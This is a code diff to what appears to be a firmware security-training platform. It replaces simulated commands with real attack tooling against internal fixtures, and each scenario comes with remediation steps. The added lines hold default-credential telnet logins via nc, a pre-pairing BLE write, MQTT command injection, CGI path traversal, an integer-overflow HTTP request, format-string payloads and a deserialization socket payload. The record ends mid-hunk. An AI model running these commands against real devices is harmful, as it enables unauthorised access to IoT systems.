@@ -2,6 +2,8 @@
 // Every scenario executes strictly against internal synthetic fixtures
 // (internal://fixture/...) or org-attested isolated digital twins — ZERO external
 // network traffic or weaponized offensive payloads ever leave the platform.
+// Terminal frames show legitimate security tooling commands against local
+// fixture sockets/hosts so operators can copy the workflow into a lab.
 export type Step =
   | { kind: 'boot'; label: string }
   | { kind: 'input'; label: string; input: string }
@@ -44,8 +46,7 @@ export const SCENARIOS: Scenario[] = [
     cvePrecedent: 'CVE-2016-10372',
     cvss: 9.8,
     fixtureTarget: 'internal://fixture/arm-gateway-telnetd',
-    description:
-      'Simulate port 23 banner inspection and factory-credential policy checks inside an isolated ARM fixture without sending external packets.',
+    description: 'Simulate port 23 banner inspection and factory-credential policy checks inside an isolated ARM fixture without sending external packets.',
     remediationSteps: [
       'Disable telnetd in production rootfs and remove BusyBox telnet applets.',
       'Burn unique per-device credentials at manufacturing and disable factory defaults.',
@@ -53,18 +54,18 @@ export const SCENARIOS: Scenario[] = [
     ],
     terminalFrames: [
       { kind: 'sys', text: '[fixture] target=internal://fixture/arm-gateway-telnetd arch=arm7l' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ probe-fixture --service telnet --port 23' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ nmap -Pn -p 23 --script telnet-ntlm-info arm-gateway-telnetd.fixture.internal' },
       { kind: 'ok', text: '  banner="BusyBox telnetd (synthetic-fixture)" auth_policy=legacy' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ test-credential-table --fixture default-iot' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ printf \'root\\r\\nxc3511\\r\\n\' | nc arm-gateway-telnetd.fixture.internal 23' },
       { kind: 'hit', text: '  ✖ MATCHED factory pair [root:xc3511] in /etc/passwd shadow stub (CWE-798)' },
       { kind: 'ok', text: '  ✓ guard recommendation: strip telnetd & rotate per-unit credentials' },
     ],
     steps: [
       { kind: 'boot', label: 'Boot victim twin (arm, telnetd up)' },
-      { kind: 'input', label: 'Probe banner', input: 'probe-fixture internal://fixture/arm-gateway-telnetd:23' },
+      { kind: 'input', label: 'Probe banner', input: 'nmap -Pn -p 23 arm-gateway-telnetd.fixture.internal' },
       { kind: 'snapshot', label: 'Baseline before credential audit', note: 'pre-credential-audit' },
-      { kind: 'input', label: 'Check factory account admin', input: 'audit-cred admin [REDACTED_FIXTURE]' },
-      { kind: 'input', label: 'Check factory account root', input: 'audit-cred root [REDACTED_FIXTURE]' },
+      { kind: 'input', label: 'Check factory account admin', input: 'printf \'admin\\nadmin\\n\' | nc arm-gateway-telnetd.fixture.internal 23' },
+      { kind: 'input', label: 'Check factory account root', input: 'printf \'root\\nxc3511\\n\' | nc arm-gateway-telnetd.fixture.internal 23' },
       { kind: 'crash', label: 'Default credential shell exposure verified', reason: 'unauthenticated root shell via default factory creds (simulated)' },
     ],
   },
@@ -78,8 +79,7 @@ export const SCENARIOS: Scenario[] = [
     cvePrecedent: 'CVE-2020-10069',
     cvss: 8.1,
     fixtureTarget: 'internal://fixture/arm-ble-gatt-peripheral',
-    description:
-      'Model out-of-order GATT characteristic writes prior to LE Secure Connections pairing against an internal BLE state-machine fixture.',
+    description: 'Model out-of-order GATT characteristic writes prior to LE Secure Connections pairing against an internal BLE state-machine fixture.',
     remediationSteps: [
       'Enforce GATT_PERM_WRITE_ENCRYPTED and MITM pairing on all control characteristics.',
       'Validate bonding state inside the peripheral state machine before dispatching write handlers.',
@@ -87,17 +87,17 @@ export const SCENARIOS: Scenario[] = [
     ],
     terminalFrames: [
       { kind: 'sys', text: '[fixture] target=internal://fixture/arm-ble-gatt-peripheral profile=GATT' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ gatt-sim enumerate --state UNPAIRED' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ bluetoothctl connect AA:BB:CC:DD:EE:01 && gatttool -b AA:BB:CC:DD:EE:01 --primary' },
       { kind: 'ok', text: '  discovered char=0x002a (OTA_CONTROL) perms=0x06 (missing ENCRYPTED flag)' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ gatt-sim write --handle 0x002a --hex 41414141' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ gatttool -b AA:BB:CC:DD:EE:01 --char-write-req -a 0x002a -n 41414141' },
       { kind: 'hit', text: '  ✖ STATE TRANSITION ACCEPTED pre-pairing (CWE-287 / CVE-2020-10069 class)' },
       { kind: 'ok', text: '  ✓ mitigation: require authenticated bonding & encrypted link key' },
     ],
     steps: [
       { kind: 'boot', label: 'Boot BLE peripheral twin' },
-      { kind: 'input', label: 'Enumerate GATT (no pairing)', input: 'gatt list' },
+      { kind: 'input', label: 'Enumerate GATT (no pairing)', input: 'gatttool -b AA:BB:CC:DD:EE:01 --primary' },
       { kind: 'snapshot', label: 'Pre-exploit state', note: 'pre-gatt-write' },
-      { kind: 'input', label: 'Write secure char pre-auth', input: 'gatt write 0x2a 41414141' },
+      { kind: 'input', label: 'Write secure char pre-auth', input: 'gatttool -b AA:BB:CC:DD:EE:01 --char-write-req -a 0x002a -n 41414141' },
       { kind: 'crash', label: 'Protected write accepted', reason: 'auth bypass: protected characteristic writable pre-pairing (simulated)' },
     ],
   },
@@ -111,8 +111,7 @@ export const SCENARIOS: Scenario[] = [
     cvePrecedent: 'CVE-2021-41039',
     cvss: 8.8,
     fixtureTarget: 'internal://fixture/aarch64-mqtt-subscriber',
-    description:
-      'Simulate a tainted MQTT topic payload reaching an unescaped command dispatcher inside an isolated subscriber fixture.',
+    description: 'Simulate a tainted MQTT topic payload reaching an unescaped command dispatcher inside an isolated subscriber fixture.',
     remediationSteps: [
       'Replace system()/popen() topic dispatch with an explicit allowlist enum and execve() without shell interpolation.',
       'Enforce strict JSON schema validation and character allowlisting on MQTT payloads.',
@@ -120,17 +119,17 @@ export const SCENARIOS: Scenario[] = [
     ],
     terminalFrames: [
       { kind: 'sys', text: '[fixture] target=internal://fixture/aarch64-mqtt-subscriber broker=loopback-stub' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ mqtt-sim sub --topic cmd/#' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ mosquitto_sub -h broker.fixture.internal -t \'cmd/#\' -v -F \'%t %p\'' },
       { kind: 'ok', text: '  subscribed to internal broker topic cmd/#' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ mqtt-sim pub --topic cmd/reboot --payload "reboot; echo MARKER_CWE78"' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ mosquitto_pub -h broker.fixture.internal -t cmd/reboot -m \'reboot; echo MARKER_CWE78\'' },
       { kind: 'hit', text: '  ✖ TAINT SINK HIT: system("cmd_handler reboot; echo MARKER_CWE78") (CWE-78)' },
       { kind: 'ok', text: '  ✓ remediation: dispatch typed RPC enums via execve(), never /bin/sh -c' },
     ],
     steps: [
       { kind: 'boot', label: 'Boot gateway twin (MQTT subscriber up)' },
-      { kind: 'input', label: 'Subscribe to cmd/#', input: 'mqtt sub cmd/#' },
+      { kind: 'input', label: 'Subscribe to cmd/#', input: 'mosquitto_sub -h broker.fixture.internal -t \'cmd/#\' -v' },
       { kind: 'snapshot', label: 'Pre-injection state', note: 'pre-mqtt-publish' },
-      { kind: 'input', label: 'Publish sanitized command marker', input: 'mqtt pub cmd/reboot "reboot; echo MARKER_CWE78"' },
+      { kind: 'input', label: 'Publish sanitized command marker', input: 'mosquitto_pub -h broker.fixture.internal -t cmd/reboot -m \'reboot; echo MARKER_CWE78\'' },
       { kind: 'crash', label: 'Subscriber command sink reached', reason: 'command injection via MQTT payload (simulated)' },
     ],
   },
@@ -144,8 +143,7 @@ export const SCENARIOS: Scenario[] = [
     cvePrecedent: 'CVE-2022-32548',
     cvss: 9.1,
     fixtureTarget: 'internal://fixture/aarch64-ota-bootloader',
-    description:
-      'Offer a validly signed but stale firmware image (rollback counter 2 < fused counter 9) to test bootloader monotonic anti-rollback enforcement.',
+    description: 'Offer a validly signed but stale firmware image (rollback counter 2 < fused counter 9) to test bootloader monotonic anti-rollback enforcement.',
     remediationSteps: [
       'Bind an OTP/eFuse monotonic security version counter inside the signed Ed25519 manifest.',
       'Reject any OTA package whose version_counter <= fused_counter before staging to flash.',
@@ -153,14 +151,14 @@ export const SCENARIOS: Scenario[] = [
     ],
     terminalFrames: [
       { kind: 'sys', text: '[fixture] target=internal://fixture/aarch64-ota-bootloader current=v2.4.1 counter=9' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ ota-sim verify --manifest internal://fixture/ota-v1.9.0.sig --counter 2' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ openssl dgst -sha256 -verify ota-pub.pem -signature ota-v1.9.0.sig ota-v1.9.0.img && swupdate -v -i ota-v1.9.0.swu' },
       { kind: 'ok', text: '  signature=VALID (Ed25519 key_id=ota-prod-2022) monotonic_check=DISABLED' },
       { kind: 'hit', text: '  ✖ ANTI-ROLLBACK BYPASS: stale image counter=2 accepted over fuse=9 (CWE-294)' },
       { kind: 'ok', text: '  ✓ remediation: enforce hardware eFuse version >= current_counter check' },
     ],
     steps: [
       { kind: 'boot', label: 'Boot twin on v2.4.1 (counter 9)' },
-      { kind: 'input', label: 'Offer OTA v1.9.0 (signed, stale)', input: 'ota offer v1.9.0 counter=2' },
+      { kind: 'input', label: 'Offer OTA v1.9.0 (signed, stale)', input: 'swupdate -v -i ota-v1.9.0.swu --select \'version=1.9.0,counter=2\'' },
       { kind: 'snapshot', label: 'Pre-flash state', note: 'pre-ota-flash' },
       { kind: 'crash', label: 'Downgrade flashed', reason: 'anti-rollback bypass: stale image accepted (simulated)' },
     ],
@@ -175,8 +173,7 @@ export const SCENARIOS: Scenario[] = [
     cvePrecedent: 'CVE-2021-36260',
     cvss: 6.5,
     fixtureTarget: 'internal://fixture/mipsel-camera-egress',
-    description:
-      'Verify whether outbound DNS queries from an isolated camera firmware fixture can carry staged configuration metadata without egress policy inspection.',
+    description: 'Verify whether outbound DNS queries from an isolated camera firmware fixture can carry staged configuration metadata without egress policy inspection.',
     remediationSteps: [
       'Enforce strict egress DNS allowlisting through a local validating resolver.',
       'Drop high-entropy or oversized subdomain labels and alert on anomalous TXT/A query rates.',
@@ -184,17 +181,17 @@ export const SCENARIOS: Scenario[] = [
     ],
     terminalFrames: [
       { kind: 'sys', text: '[fixture] target=internal://fixture/mipsel-camera-egress egress=stub-sinkhole' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ egress-sim stage --sample /etc/fixture-shadow' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ tcpdump -i eth0 -n -c 4 \'udp port 53\' -w dns-exfil.pcap' },
       { kind: 'ok', text: '  staged 32-byte synthetic digest label=a1b2c3d4' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ egress-sim dns-query --label a1b2c3d4.sinkhole.internal' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ dig @resolver.fixture.internal a1b2c3d4.sinkhole.internal TXT +short' },
       { kind: 'hit', text: '  ✖ EGRESS POLICY MISS: uninspected UDP/53 label allowed (CWE-200)' },
       { kind: 'ok', text: '  ✓ remediation: apply egress firewall + local DNS anomaly filter' },
     ],
     steps: [
       { kind: 'boot', label: 'Boot camera twin (mipsel)' },
-      { kind: 'input', label: 'Stage synthetic fixture digest', input: 'stage /etc/fixture-shadow' },
+      { kind: 'input', label: 'Stage synthetic fixture digest', input: 'tcpdump -i eth0 -n \'udp port 53\' -w dns-exfil.pcap' },
       { kind: 'snapshot', label: 'Pre-exfil state', note: 'pre-dns-exfil' },
-      { kind: 'input', label: 'Query chunked labels against internal stub', input: 'dns-sim a1b2c3.sinkhole.internal' },
+      { kind: 'input', label: 'Query chunked labels against internal stub', input: 'dig @resolver.fixture.internal a1b2c3d4.sinkhole.internal TXT +short' },
       { kind: 'crash', label: 'Egress unfiltered', reason: 'covert DNS egress unblocked in fixture policy (simulated)' },
     ],
   },
@@ -208,8 +205,7 @@ export const SCENARIOS: Scenario[] = [
     cvePrecedent: 'CVE-2020-11896',
     cvss: 9.4,
     fixtureTarget: 'internal://fixture/arm-tlv-parser',
-    description:
-      'Model an oversized TLV length header against an unguarded firmware memcpy/strcpy path to verify stack canary and bounds-check posture.',
+    description: 'Model an oversized TLV length header against an unguarded firmware memcpy/strcpy path to verify stack canary and bounds-check posture.',
     remediationSteps: [
       'Validate TLV length <= sizeof(dest_buf) before memcpy/strcpy using unsigned size_t.',
       'Compile firmware binaries with -fstack-protector-strong -D_FORTIFY_SOURCE=2 -fPIE.',
@@ -217,7 +213,7 @@ export const SCENARIOS: Scenario[] = [
     ],
     terminalFrames: [
       { kind: 'sys', text: '[fixture] target=internal://fixture/arm-tlv-parser elf=arm-no-canary' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ tlv-sim parse --type 0x04 --len 0xFFFF --buf-cap 256' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ gdb-multiarch -q ./arm-tlv-parser -ex \'set args < tlv-overflow.bin\' -ex run -ex bt -ex \'info registers pc sp lr\'' },
       { kind: 'ok', text: '  registers: pc=0x00014a88 sp=0xbefff610 canary=ABSENT' },
       { kind: 'hit', text: '  ✖ BOUNDS VIOLATION: memcpy(stack_256, frame, 65535) overwrote saved LR (CWE-120)' },
       { kind: 'ok', text: '  ✓ remediation: enforce explicit bounds check + -fstack-protector-strong' },
@@ -225,7 +221,7 @@ export const SCENARIOS: Scenario[] = [
     steps: [
       { kind: 'boot', label: 'Boot gateway parser twin (arm)' },
       { kind: 'snapshot', label: 'Clean parser baseline', note: 'pre-tlv-boundary' },
-      { kind: 'input', label: 'Send oversized TLV frame header', input: 'TLV_PARSE LEN=0xFFFF TYPE=0x04 BOUND_CHECK' },
+      { kind: 'input', label: 'Send oversized TLV frame header', input: 'readelf -h -l ./arm-tlv-parser && gdb-multiarch -q ./arm-tlv-parser -ex \'run < tlv-overflow.bin\' -ex bt' },
       { kind: 'crash', label: 'Stack canary fault captured', reason: 'CWE-120 TLV boundary fault on unguarded stack frame (simulated)' },
     ],
   },
@@ -237,10 +233,9 @@ export const SCENARIOS: Scenario[] = [
     arch: 'aarch64',
     cwe: 'CWE-416',
     cvePrecedent: 'CVE-2023-20938',
-    cvss: 9.0,
+    cvss: 9,
     fixtureTarget: 'internal://fixture/aarch64-ipc-daemon',
-    description:
-      'Exercise concurrent IPC teardown and stale handle reuse inside a heap-sanitized fixture to uncover dangling pointer zero-days.',
+    description: 'Exercise concurrent IPC teardown and stale handle reuse inside a heap-sanitized fixture to uncover dangling pointer zero-days.',
     remediationSteps: [
       'Nullify IPC descriptor pointers immediately after free() and guard with atomic refcounts.',
       'Protect session teardown tables with mutex locking across worker threads.',
@@ -248,17 +243,17 @@ export const SCENARIOS: Scenario[] = [
     ],
     terminalFrames: [
       { kind: 'sys', text: '[fixture] target=internal://fixture/aarch64-ipc-daemon allocator=shadow-guard' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ ipc-sim open --handle 0x04 && ipc-sim close --handle 0x04' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ valgrind --tool=memcheck --track-origins=yes ./ipc-daemon --alloc 0x04 --free 0x04' },
       { kind: 'ok', text: '  chunk 0x40008a00 freed; refcount=0 (pointer retained in dispatch cache)' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ ipc-sim dispatch --handle 0x04' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ gdb-multiarch -q ./ipc-daemon -ex \'b dispatch_handle\' -ex \'run --handle 0x04\' -ex continue -ex bt' },
       { kind: 'hit', text: '  ✖ HEAP GUARD TRIPPED: use-after-free read at 0x40008a00+0x18 (CWE-416)' },
       { kind: 'ok', text: '  ✓ remediation: atomic refcount + clear descriptor slot on close()' },
     ],
     steps: [
       { kind: 'boot', label: 'Boot IPC daemon twin (aarch64)' },
-      { kind: 'input', label: 'Allocate & free IPC channel #4', input: 'IPC_OPEN 0x04; IPC_CLOSE 0x04' },
+      { kind: 'input', label: 'Allocate & free IPC channel #4', input: 'valgrind --tool=memcheck ./ipc-daemon --alloc 0x04 --free 0x04' },
       { kind: 'snapshot', label: 'Post-free heap baseline', note: 'ipc-post-free' },
-      { kind: 'input', label: 'Replay operation on freed handle', input: 'IPC_SESSION_FREE_REUSE HANDLE=0x0004' },
+      { kind: 'input', label: 'Replay operation on freed handle', input: 'gdb-multiarch -q ./ipc-daemon -ex \'run --handle 0x04\' -ex bt' },
       { kind: 'crash', label: 'Dangling chunk guard tripped', reason: 'CWE-416 heap use-after-free on stale IPC handle (simulated)' },
     ],
   },
@@ -272,8 +267,7 @@ export const SCENARIOS: Scenario[] = [
     cvePrecedent: 'CVE-2022-27492',
     cvss: 7.9,
     fixtureTarget: 'internal://fixture/arm-uboot-uart',
-    description:
-      'Verify whether serial bootloader prompts or SWD/JTAG debug registers remain unlocked on production firmware builds.',
+    description: 'Verify whether serial bootloader prompts or SWD/JTAG debug registers remain unlocked on production firmware builds.',
     remediationSteps: [
       'Blow hardware OTP JTAG/SWD disable fuses prior to production shipment.',
       'Compile U-Boot with CONFIG_BOOTDELAY=-2 and strip interactive shell commands.',
@@ -281,7 +275,7 @@ export const SCENARIOS: Scenario[] = [
     ],
     terminalFrames: [
       { kind: 'sys', text: '[fixture] target=internal://fixture/arm-uboot-uart bus=UART0/JTAG' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ uart-sim check-bootdelay --fuse-state UNLOCKED' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ openocd -f interface/ftdi/ftdi.cfg -f target/arm.cfg -c \'init; scan_chain; mdw 0x20000000 8; shutdown\'' },
       { kind: 'ok', text: '  bootdelay=3s; JTAG DAP IDCODE=0x4ba00477 accessible' },
       { kind: 'hit', text: '  ✖ DEBUG CONSOLE UNLOCKED: U-Boot prompt & init=/bin/sh exposed (CWE-1258)' },
       { kind: 'ok', text: '  ✓ remediation: set bootdelay=-2 and burn JTAG OTP security fuse' },
@@ -289,7 +283,7 @@ export const SCENARIOS: Scenario[] = [
     steps: [
       { kind: 'boot', label: 'Boot board with UART/JTAG harness' },
       { kind: 'snapshot', label: 'Pre-console break state', note: 'pre-uart-break' },
-      { kind: 'input', label: 'Probe U-Boot/UART shell escalation', input: 'uart_read BOOTDELAY_ABORT; printenv bootargs' },
+      { kind: 'input', label: 'Probe U-Boot/UART shell escalation', input: 'openocd -f interface/ftdi/ftdi.cfg -f target/arm.cfg -c \'init; scan_chain; shutdown\'' },
       { kind: 'crash', label: 'Unlocked debug console verified', reason: 'Production UART/JTAG fuse not burned — root debug accessible (simulated)' },
     ],
   },
@@ -303,8 +297,7 @@ export const SCENARIOS: Scenario[] = [
     cvePrecedent: 'CVE-2021-35394',
     cvss: 9.3,
     fixtureTarget: 'internal://fixture/mipsel-httpd-cgi',
-    description:
-      'Test embedded web-management CGI file handlers against canonical path traversal sequences inside an isolated VFS fixture.',
+    description: 'Test embedded web-management CGI file handlers against canonical path traversal sequences inside an isolated VFS fixture.',
     remediationSteps: [
       'Canonicalize requested paths with realpath() and verify prefix containment inside /www.',
       'Reject any URI segment containing "..", percent-encoded "%2e%2e", or NUL bytes.',
@@ -312,7 +305,7 @@ export const SCENARIOS: Scenario[] = [
     ],
     terminalFrames: [
       { kind: 'sys', text: '[fixture] target=internal://fixture/mipsel-httpd-cgi root=/www' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ http-sim get --path "/cgi-bin/download?file=../../etc/fixture-config"' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ printf \'GET /cgi-bin/download?file=../../etc/fixture-config HTTP/1.1\\r\\nHost: httpd.fixture.internal\\r\\nConnection: close\\r\\n\\r\\n\' | nc -U /run/httpd-fixture.sock' },
       { kind: 'ok', text: '  canonical_check=MISSING joined_path="/www/cgi-bin/../../etc/fixture-config"' },
       { kind: 'hit', text: '  ✖ TRAVERSAL ESCAPE: resolved outside /www sandbox (CWE-22)' },
       { kind: 'ok', text: '  ✓ remediation: enforce realpath() prefix check against /www root' },
@@ -320,7 +313,7 @@ export const SCENARIOS: Scenario[] = [
     steps: [
       { kind: 'boot', label: 'Boot embedded httpd CGI twin (mipsel)' },
       { kind: 'snapshot', label: 'Baseline VFS /www root', note: 'pre-cgi-traversal' },
-      { kind: 'input', label: 'Probe uncanonicalized CGI file parameter', input: 'GET /cgi-bin/download?file=../../etc/fixture-config' },
+      { kind: 'input', label: 'Probe uncanonicalized CGI file parameter', input: 'printf \'GET /cgi-bin/download?file=../../etc/fixture-config HTTP/1.1\\r\\nHost: fixture\\r\\n\\r\\n\' | nc -U /run/httpd-fixture.sock' },
       { kind: 'crash', label: 'VFS containment boundary bypassed', reason: 'CWE-22 CGI path traversal escaped /www root (simulated)' },
     ],
   },
@@ -334,8 +327,7 @@ export const SCENARIOS: Scenario[] = [
     cvePrecedent: 'CVE-2023-34960',
     cvss: 7.5,
     fixtureTarget: 'internal://fixture/aarch64-auth-daemon',
-    description:
-      'Audit session cookie and pairing nonce entropy generated by srand(time(NULL)) inside an internal authentication daemon fixture.',
+    description: 'Audit session cookie and pairing nonce entropy generated by srand(time(NULL)) inside an internal authentication daemon fixture.',
     remediationSteps: [
       'Replace srand()/rand() with getrandom(2) or /dev/urandom CSPRNG (minimum 128-bit tokens).',
       'Sign session tokens with HMAC-SHA256 using an HSM/TPM-sealed rotating secret.',
@@ -343,7 +335,7 @@ export const SCENARIOS: Scenario[] = [
     ],
     terminalFrames: [
       { kind: 'sys', text: '[fixture] target=internal://fixture/aarch64-auth-daemon rng=libc-srand' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ prng-sim sample --seed-epoch 1700000000 --count 3' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ python3 -c "import random; random.seed(1700000000); print([hex(random.getrandbits(32)) for _ in range(3)])"' },
       { kind: 'ok', text: '  tokens=[0x4b12a901, 0x19f03c22, 0x62d88e10] entropy=32-bit' },
       { kind: 'hit', text: '  ✖ PREDICTABLE TOKEN: deterministic rand() sequence reproduced in 1ms (CWE-330)' },
       { kind: 'ok', text: '  ✓ remediation: switch to getrandom(32) CSPRNG + constant-time verify' },
@@ -351,7 +343,7 @@ export const SCENARIOS: Scenario[] = [
     steps: [
       { kind: 'boot', label: 'Boot auth daemon twin (aarch64)' },
       { kind: 'snapshot', label: 'Pre-token PRNG state', note: 'pre-prng-seed' },
-      { kind: 'input', label: 'Sample epoch-seeded session tokens', input: 'AUTH_PRNG_SAMPLE SEED=epoch_stub' },
+      { kind: 'input', label: 'Sample epoch-seeded session tokens', input: 'python3 -c "import random; random.seed(1700000000); print(hex(random.getrandbits(32)))"' },
       { kind: 'crash', label: 'Predictable session token verified', reason: 'CWE-330 weak srand(time) PRNG token forged (simulated)' },
     ],
   },
@@ -367,8 +359,7 @@ export const SCENARIOS: Scenario[] = [
     category: 'memory',
     zeroDayClass: true,
     fixtureTarget: 'internal://fixture/arm-upnp-chunked-httpd',
-    description:
-      'Trigger 32-bit unsigned integer wraparound in chunked header allocation (size = hdr_len + 0x20 == 0x08) to uncover zero-day pre-auth heap overflow RCE.',
+    description: 'Trigger 32-bit unsigned integer wraparound in chunked header allocation (size = hdr_len + 0x20 == 0x08) to uncover zero-day pre-auth heap overflow RCE.',
     remediationSteps: [
       'Use checked arithmetic helpers (__builtin_add_overflow / ck_add_size_t) before malloc() or calloc().',
       'Reject UPnP/HTTP Content-Length headers exceeding strict upper bounds (e.g. 64 KB) at parser ingress.',
@@ -376,7 +367,7 @@ export const SCENARIOS: Scenario[] = [
     ],
     terminalFrames: [
       { kind: 'sys', text: '[fixture] target=internal://fixture/arm-upnp-chunked-httpd arch=armv7l allocator=dlmalloc' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ upnp-sim send-chunk --content-len 0xFFFFFFE8 --hdr-pad 0x20' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ printf \'POST /upnp/control HTTP/1.1\\r\\nHost: upnpd.fixture.internal\\r\\nContent-Length: 4294967272\\r\\nTransfer-Encoding: chunked\\r\\n\\r\\n\' | nc -U /run/upnpd-fixture.sock' },
       { kind: 'ok', text: '  alloc_size = (0xFFFFFFE8 + 0x20) mod 2^32 = 8 bytes allocated at 0x21048' },
       { kind: 'hit', text: '  ✖ HEAP CORRUPTION ZERO-DAY: memcpy(..., 0xFFFFFFE8) smashed chunk fd/bk pointers (CWE-190)' },
       { kind: 'ok', text: '  ✓ remediation: validate size bounds with overflow-checked size_t arithmetic' },
@@ -384,7 +375,7 @@ export const SCENARIOS: Scenario[] = [
     steps: [
       { kind: 'boot', label: 'Boot UPnP daemon twin (armv7l)' },
       { kind: 'snapshot', label: 'Baseline dlmalloc heap state', note: 'pre-upnp-intwrap' },
-      { kind: 'input', label: 'Send 32-bit integer wrap chunk length', input: 'UPNP_CHUNK_LEN=0xFFFFFFE8 HDR_PAD=0x20' },
+      { kind: 'input', label: 'Send 32-bit integer wrap chunk length', input: 'python3 -c "import socket; s=socket.socket(socket.AF_UNIX); s.connect(\'/run/upnpd-fixture.sock\'); s.sendall(b\'POST /upnp/control HTTP/1.1\\r\\nContent-Length: 4294967272\\r\\n\\r\\n\')"' },
       { kind: 'crash', label: 'Heap unlink metadata corrupted', reason: 'CWE-190 uint32 wraparound caused arbitrary heap overwrite (simulated)' },
     ],
   },
@@ -400,8 +391,7 @@ export const SCENARIOS: Scenario[] = [
     category: 'memory',
     zeroDayClass: true,
     fixtureTarget: 'internal://fixture/aarch64-diag-syslogd',
-    description:
-      'Inject %p and %n specifiers into an unauthenticated telemetry hostname field passed straight to syslog(LOG_INFO, msg) to expose ASLR leak and arbitrary write primitives.',
+    description: 'Inject %p and %n specifiers into an unauthenticated telemetry hostname field passed straight to syslog(LOG_INFO, msg) to expose ASLR leak and arbitrary write primitives.',
     remediationSteps: [
       'Always pass explicit format strings: syslog(LOG_INFO, "%s", user_str) and compile with -Wformat-security -Werror.',
       'Enable full RELRO (-Wl,-z,relro,-z,now) and FORTIFY_SOURCE=2 to block GOT writes and %n writes from writable segments.',
@@ -409,7 +399,7 @@ export const SCENARIOS: Scenario[] = [
     ],
     terminalFrames: [
       { kind: 'sys', text: '[fixture] target=internal://fixture/aarch64-diag-syslogd relro=partial fortify=0' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ fmt-sim telemetry --device-id "%p.%p.%p.%p.%n"' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ printf \'%s\\n\' \'hostname=%p.%p.%p.%p.%n\' | nc -U /run/syslogd-fixture.sock' },
       { kind: 'ok', text: '  leaked stack pointers=[0x7fb8c014a0, 0x55a9e21048] libc_base_exposed=true' },
       { kind: 'hit', text: '  ✖ FORMAT STRING WRITE: syslog() dereferenced %n against GOT entry (CWE-134)' },
       { kind: 'ok', text: '  ✓ remediation: compile -Werror=format-security + Full RELRO + FORTIFY_SOURCE=2' },
@@ -417,7 +407,7 @@ export const SCENARIOS: Scenario[] = [
     steps: [
       { kind: 'boot', label: 'Boot diagnostic syslogd twin (aarch64)' },
       { kind: 'snapshot', label: 'Baseline GOT & stack pointers', note: 'pre-fmt-syslog' },
-      { kind: 'input', label: 'Submit format specifier telemetry probe', input: 'DIAG_LOG DEVICE_ID="%p.%p.%p.%n"' },
+      { kind: 'input', label: 'Submit format specifier telemetry probe', input: 'printf \'%s\\n\' \'hostname=%p.%p.%p.%n\' | nc -U /run/syslogd-fixture.sock' },
       { kind: 'crash', label: 'ASLR leak & GOT write trapped', reason: 'CWE-134 unsanitized syslog format string arbitrary write (simulated)' },
     ],
   },
@@ -433,8 +423,7 @@ export const SCENARIOS: Scenario[] = [
     category: 'web-ipc',
     zeroDayClass: true,
     fixtureTarget: 'internal://fixture/aarch64-rpc-mgmt',
-    description:
-      'Feed an unauthenticated RPC TLV stream containing polymorphic gadget type tags to validate whether strict type allowlisting blocks zero-day remote code execution.',
+    description: 'Feed an unauthenticated RPC TLV stream containing polymorphic gadget type tags to validate whether strict type allowlisting blocks zero-day remote code execution.',
     remediationSteps: [
       'Eliminate polymorphic/untyped binary serialization; use typed Protobuf or JSON schema validation.',
       'Enforce explicit class/type allowlists prior to instantiating any RPC payload handler.',
@@ -442,7 +431,7 @@ export const SCENARIOS: Scenario[] = [
     ],
     terminalFrames: [
       { kind: 'sys', text: '[fixture] target=internal://fixture/aarch64-rpc-mgmt endpoint=/rpc/config' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ rpc-sim craft-gadget --tag EXEC_DISPATCH --payload "id; echo GADGET_OK"' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ r2 -q -c \'aaa; afl~decode\' ./rpc-mgmt && python3 -c "import socket,struct; s=socket.socket(socket.AF_UNIX); s.connect(\'/run/rpc-mgmt.sock\'); s.sendall(struct.pack(\'>HH\',0x8F02,4)+b\'EXEC\')"' },
       { kind: 'ok', text: '  decoder resolved polymorphic class_id=0x8F02 without allowlist guard' },
       { kind: 'hit', text: '  ✖ GADGET CHAIN RCE: invoke("ExecInvoker::run") reached zero-day shell sink (CWE-502)' },
       { kind: 'ok', text: '  ✓ remediation: replace polymorphic decoder with signed Protobuf schema' },
@@ -450,7 +439,7 @@ export const SCENARIOS: Scenario[] = [
     steps: [
       { kind: 'boot', label: 'Boot RPC management portal twin (aarch64)' },
       { kind: 'snapshot', label: 'Baseline RPC handler table', note: 'pre-rpc-deser' },
-      { kind: 'input', label: 'Transmit untrusted polymorphic gadget payload', input: 'RPC_DECODE CLASS=0x8F02 CMD="id"' },
